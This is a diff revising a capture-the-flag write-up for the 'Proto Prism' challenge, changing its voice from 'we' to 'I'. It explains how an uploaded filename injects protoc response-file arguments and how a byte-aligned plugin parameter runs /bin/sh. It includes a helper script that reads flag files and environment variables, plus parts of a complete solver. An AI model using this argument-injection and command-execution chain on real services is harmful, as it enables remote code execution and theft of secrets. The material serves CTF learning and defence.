@@ -9,7 +9,7 @@
 
 Proto Prism accepts a ZIP bundle containing `.proto` files and converts their service definitions into an Insomnia collection. The generated collection includes the original protobuf source in each `protoText` field.
 
-The vulnerability was not in the Insomnia format itself. The backend passed filenames to the Protocol Buffers compiler (`protoc`) in a way that allowed an uploaded filename to become a **response-file argument**. A second file in the archive then supplied arbitrary compiler options, including the path of a custom code-generation plugin. By selecting `/bin/sh` as the plugin and carefully arranging bytes in the plugin request, we obtained shell execution. Finally, the exploit wrote the flag into a `.proto` file, which the application reflected in its JSON response.
+The vulnerability was not in the Insomnia format itself. The backend passed filenames to the Protocol Buffers compiler (`protoc`) in a way that allowed an uploaded filename to become a **response-file argument**. A second file in the archive then supplied arbitrary compiler options, including the path of a custom code-generation plugin. I selected `/bin/sh` as the plugin and used the layout of its binary input to execute shell commands. I then wrote the flag into a `.proto` file so the application would return it in the generated JSON.
 
 The exploit chain is:
 
@@ -19,7 +19,7 @@ ZIP upload
     → root-level args.proto supplies attacker-controlled compiler flags
     → --plugin=protoc-gen-f3=/bin/sh and --f3_out=. launch a shell
     → --f3_opt injects shell syntax into the binary CodeGeneratorRequest
-    → exec sh h; executes our uploaded helper script
+    → exec sh h; executes the uploaded helper script
     → helper writes the flag into a .proto source file
     → generated Insomnia collection returns the modified protoText
 ```
@@ -28,7 +28,7 @@ ZIP upload
 
 The application provides an `example.zip` containing `protos/service.proto`. Uploading it produces an Insomnia JSON collection with a workspace, a protobuf file, and the `GetOrder` and `WatchOrder` gRPC requests.
 
-We initially tested filenames with leading dashes and special characters. Most ordinary names were accepted, but `protos/@args.proto` alone failed with HTTP 400. The behavior changed when we added a file named `args.proto` **at the ZIP root**:
+I started by testing filenames with leading dashes and special characters. Most ordinary names were accepted, but `protos/@args.proto` alone failed with HTTP 400. The behavior changed when I added `args.proto` **at the ZIP root**:
 
 | ZIP contents / `args.proto` content | HTTP |
 | --- | --- |
@@ -39,9 +39,9 @@ We initially tested filenames with leading dashes and special characters. Most o
 | Above + root `args.proto` containing `--error_format=gcc` | 200 |
 | Above + root `args.proto` containing `--error_format=fork3_invalid` | 400 |
 
-The contrast between valid and invalid `--error_format` values established that `protoc` was parsing the root-level `args.proto` as a response file, rather than merely treating it as uploaded content.
+The contrast between valid and invalid `--error_format` values showed me that `protoc` was parsing the root-level `args.proto` as a response file, rather than merely treating it as uploaded content.
 
-An important detail was the ZIP metadata. Recreating entries with Python's default `ZipInfo` attributes caused otherwise valid controls to fail. The working archive builder copied the metadata from the official example entry:
+I also ran into a ZIP metadata issue: recreating entries with Python's default `ZipInfo` attributes caused otherwise valid controls to fail. Copying the metadata from the official example entry made those tests work:
 
 ```python
 import copy
@@ -58,7 +58,7 @@ def add_file(z, filename, content):
 
 ### Turning compiler arguments into plugin execution
 
-Once we controlled the response file, we registered a custom protobuf plugin:
+Once I had control of the response file, I registered a custom protobuf plugin:
 
 ```text
 --plugin=protoc-gen-f3=/bin/true
@@ -67,7 +67,7 @@ Once we controlled the response file, we registered a custom protobuf plugin:
 
 `--plugin` specifies the executable and `--f3_out=.` requests the corresponding generator. The critical distinction is that registering a plugin alone does not run it; the output flag is what invokes it.
 
-We checked execution by changing only the executable:
+I checked whether the plugin was actually executed by changing only its executable:
 
 | Plugin executable | HTTP |
 | --- | --- |
@@ -76,15 +76,15 @@ We checked execution by changing only the executable:
 | `/nonexistent/f3` | 400 |
 | `/bin/true` (repeat) | 200 |
 
-This gave strong evidence that the application was launching an attacker-selected executable. However, passing `/bin/sleep 3` as the plugin path failed: the plugin setting expected a path, not a shell command line.
+The different responses indicated that the application was launching the executable I supplied. I also tried `/bin/sleep 3` as the plugin path, but it failed: the plugin setting expected a path, not a shell command line.
 
 ### Exploiting the binary plugin request
 
 The protobuf compiler sends a serialized `CodeGeneratorRequest` to a plugin's standard input. Setting `/bin/sh` as the plugin makes the shell interpret that **binary protobuf message** as shell input. Most bytes are not valid shell syntax, so simply pointing the plugin at `/bin/sh` returned HTTP 400.
 
-The breakthrough was the plugin parameter. The `--f3_opt` flag populates the request's `parameter` field, and its length is encoded as a protobuf varint. For a **10-byte parameter**, the length byte is `0x0a` — also the newline character for the shell.
+The useful control turned out to be the plugin parameter. The `--f3_opt` flag populates the request's `parameter` field, and its length is encoded as a protobuf varint. For a **10-byte parameter**, the length byte is `0x0a` — also the newline character for the shell.
 
-We used a single compilable file named `#foo.proto`, also 10 bytes long, to keep the beginning of the request predictable, and supplied:
+I used a single compilable file named `#foo.proto`, also 10 bytes long, to keep the beginning of the request predictable, and supplied:
 
 ```text
 --plugin=protoc-gen-f3=/bin/sh
@@ -94,7 +94,7 @@ We used a single compilable file named `#foo.proto`, also 10 bytes long, to keep
 
 `sleep 3;#x` is exactly 10 bytes. The newline represented by the serialized length byte positions this text as an executable shell command; `#x` comments out the rest of the shell line.
 
-The timing test confirmed the effect:
+I compared the response times to test whether the shell was executing the parameter:
 
 | `--f3_opt` value | HTTP | Response times |
 | --- | --- | --- |
@@ -102,13 +102,13 @@ The timing test confirmed the effect:
 | `sleep 3;#x` (10 bytes) | 400 | 4.339 s, 4.268 s |
 | `sleep 3;#xx` (11 bytes) | 400 | 1.295 s |
 
-The median response-time difference between the 10-byte controls was **2.999 seconds**. The 11-byte control lost the delay, supporting the byte-alignment hypothesis. This provided timing-based evidence of shell command execution even though `protoc` still returned an error through the application (HTTP 400).
+The median response-time difference between the 10-byte controls was **2.999 seconds**. The 11-byte control lost the delay, which supported the byte-alignment explanation. I had timing-based evidence of shell command execution even though the application still returned HTTP 400.
 
 ### Escaping the 10-byte limit
 
-Ten bytes are not enough to hold a useful flag-reading payload. Instead, we used those bytes to invoke a script stored as an ordinary auxiliary file in the same ZIP archive.
+Ten bytes were not enough for a useful flag-reading payload, so I used them to invoke a script stored as another file in the ZIP archive.
 
-The first working parameter was:
+My first working parameter was:
 
 ```text
 sh helper;
@@ -116,7 +116,7 @@ sh helper;
 
 The root-level `helper` file contained a normal shell script. It did not require executable permissions because the shell interpreted it directly. With `sleep 3` inside `helper`, the request took roughly three seconds longer than with `sleep 0`, confirming execution of the uploaded script.
 
-The remaining issue was that the parent shell resumed parsing binary protobuf bytes after the helper returned, which resulted in HTTP 400. We fixed that with a different, still exactly 10-byte parameter:
+The helper executed, but the parent shell continued parsing the remaining binary protobuf input and the request ended with HTTP 400. I changed the parameter to another 10-byte string:
 
 ```text
 exec sh h;
@@ -128,16 +128,16 @@ This change gave HTTP 200 for a helper containing `exit 0` and HTTP 200 with an 
 
 ### Reading the flag through `protoText`
 
-The application returned the original `.proto` contents as `protoText` in its Insomnia JSON. We tested whether that source was read **after** the plugin finished by appending a unique comment from the helper:
+The application returned the original `.proto` contents as `protoText` in its Insomnia JSON. I checked whether the application read that source **after** the plugin finished by having the helper append a unique comment:
 
 ```sh
 printf '\n// FORK3_EXEC_RETURN_28\n' >> 'protos/#foo.proto'
 exit 0
 ```
 
-The server returned **HTTP 200**, and `FORK3_EXEC_RETURN_28` appeared both in the raw JSON and in the protobuf resource's `protoText`. This established a reliable, in-band output channel.
+The server returned **HTTP 200**, and `FORK3_EXEC_RETURN_28` appeared both in the raw JSON and in the protobuf resource's `protoText`. That gave me an in-band way to retrieve command output.
 
-The final helper searched common challenge flag locations and selected environment variables. For readable candidate files, it added the contents to the protobuf source as comments, preserving valid `.proto` syntax:
+I then had the helper search common challenge flag locations and selected environment variables. For readable candidate files, it added the contents to the protobuf source as comments, preserving valid `.proto` syntax:
 
 ```sh
 TARGET='protos/#foo.proto'
@@ -158,26 +158,25 @@ for f in /flag /flag.txt /app/flag /app/flag.txt \
 done
 ```
 
-The final scan also checked additional standard directories and flag-related environment variables. The flag was recovered through this source-mutation readback. The exact on-server flag location was not established by the shared results, so it is not assumed here.
+I expanded the scan to additional directories and flag-related environment variables, then recovered the flag through the modified `protoText` returned in the response. I did not retain evidence of the exact file path where the server stored it.
 
 ### Exploit flow
 
-1. Download the official example archive and preserve its ZIP entry metadata.
-2. Upload a ZIP with `protos/#foo.proto`, `protos/@args.proto`, root `args.proto`, and root `h`.
-3. Make `args.proto` contain the plugin selection, the 10-byte `--f3_opt=exec sh h;`, and `--f3_out=.`.
-4. `protoc` expands `@args.proto`, reads the attacker-controlled arguments and invokes `/bin/sh` as its `f3` plugin.
-5. The binary `CodeGeneratorRequest` aligns the 10-byte parameter so the shell executes `exec sh h;`.
-6. The uploaded helper runs, reads the flag, and appends its value as a comment to `protos/#foo.proto`.
-7. The replacement shell exits successfully, allowing the backend to generate its Insomnia collection.
-8. Extract the flag from the returned `protoText` field.
+1. I downloaded the official example archive and preserved the ZIP entry metadata.
+2. I built a four-file ZIP containing `protos/#foo.proto`, `protos/@args.proto`, `args.proto` at the archive root, and the helper `h`.
+3. In `args.proto`, I set the plugin path to `/bin/sh`, passed the 10-byte parameter `exec sh h;`, and enabled the generator with `--f3_out=.`.
+4. `protoc` expanded the response file and launched `/bin/sh` as the `f3` plugin. The serialized `CodeGeneratorRequest` placed my parameter where the shell would interpret it as a command.
+5. The helper read candidate flag data and appended it as comments to `protos/#foo.proto`.
+6. With `exec` preventing the original shell from parsing the remaining binary input, the application generated the Insomnia collection and returned the modified `protoText`.
+7. I extracted the flag from that response.
 
 ### Complete exploit
 
 The following Python script consolidates the attack into a single implementation: it builds the four-file ZIP, launches a temporary challenge instance, submits the archive, and extracts data reflected in `protoText`.
 
-The solver was **reconstructed from the original exploitation workflow**, rather than rerun as one end-to-end script. Its individual primitives and the flag recovery were confirmed during the challenge.
+I put this script together from the commands and tests I used during the challenge. I verified the individual steps and recovered the flag, but I have not rerun this consolidated version end to end.
 
-To reproduce it, save the official `example.zip` at `/root/fork3/proto-prism/example.zip` and run the Python code in that environment, with `curl` installed and access to the instance manager at `challs.glacierctf.com:13376`. The service may no longer be available after the competition.
+The script expects the official `example.zip` at `/root/fork3/proto-prism/example.zip`, along with `curl` and access to the instance manager at `challs.glacierctf.com:13376`. The service may no longer be available after the competition.
 
 ```python
 import socket
@@ -212,7 +211,6 @@ package fork3.trigger;
 message Trigger { string value = 1; }
 '''
 
-# Maintain the manager TCP connection while the temporary instance runs.
 HELPER = r'''#!/bin/sh
 TARGET='protos/#foo.proto'
 MARK='FORK3_FLAG_SCAN_29'
@@ -301,7 +299,6 @@ with zipfile.ZipFile(PAYLOAD) as archive:
 print('PAYLOAD:', PAYLOAD)
 print('ARGUMENTS:', ARGS.decode())
 
-# Maintain the manager TCP connection while the temporary instance runs.
 manager = None
 try:
     manager = socket.create_connection((HOST, PORT), timeout=8)
@@ -422,6 +419,6 @@ gctf{resp0nse_files_are_arguments_t00}
 
 ### Takeaway
 
-The ZIP was presented as a container for protobuf source, but one specially named file crossed the boundary into **compiler command-line arguments**. That unlocked a second boundary: user-controlled plugin configuration became process execution. The final trick was not merely invoking a shell; it was aligning a binary protobuf field so its bytes became shell syntax, then using `exec` to avoid parsing the remaining binary input.
+The ZIP was presented as a container for protobuf source, but one specially named file crossed the boundary into **compiler command-line arguments**. That unlocked a second boundary: user-controlled plugin configuration became process execution. The part that took the most care was aligning a binary protobuf field so its bytes became shell syntax, then using `exec` to avoid parsing the remaining binary input.
 
 The final readback depended on the application's post-compilation handling of `.proto` source: a helper could append a comment containing the flag, which was then returned in `protoText`. The broader lesson is to keep uploaded filenames and file contents from influencing compiler arguments, executable selection, or later response generation.
